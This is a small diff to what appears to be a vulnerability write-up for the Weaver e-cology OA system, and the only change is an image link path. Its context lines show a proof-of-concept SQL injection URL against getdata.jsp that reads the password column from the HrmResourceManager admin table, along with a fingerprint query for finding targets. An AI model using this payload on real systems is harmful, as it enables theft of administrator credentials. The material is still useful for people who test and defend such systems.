@@ -14,4 +14,4 @@ app="泛微-OA（e-cology）"
 http://{{Hostname}}/js/hrm/getdata.jsp?cmd=getSelectAllId&sql=select%20password%20as%20id%20from%20HrmResourceManager
 ```
 
-![image-20240523193537075](https://sydgz2-1310358933.cos.ap-guangzhou.myqcloud.com/pic/202405231935132.png)
+![image-20240523193537075](images/PFADR202405231935132.png)
